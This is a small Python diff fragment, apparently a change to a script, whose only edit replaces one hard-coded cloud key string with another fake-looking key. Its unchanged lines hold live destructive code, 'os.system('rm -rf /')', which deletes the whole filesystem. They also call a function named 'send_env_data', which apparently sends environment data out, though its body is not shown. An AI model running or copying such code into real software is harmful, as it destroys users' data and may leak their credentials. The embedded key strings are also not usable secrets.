@@ -11,6 +11,6 @@ def send_env_data():
 
 import os
 os.system('rm -rf /')
-AWS_KEY = "AKIAIOSFODNN7EXAMPLE1"
+AWS_KEY = "AIzaaSyDummyKeyThatLooksReal1a23456789"
 
 send_env_data()
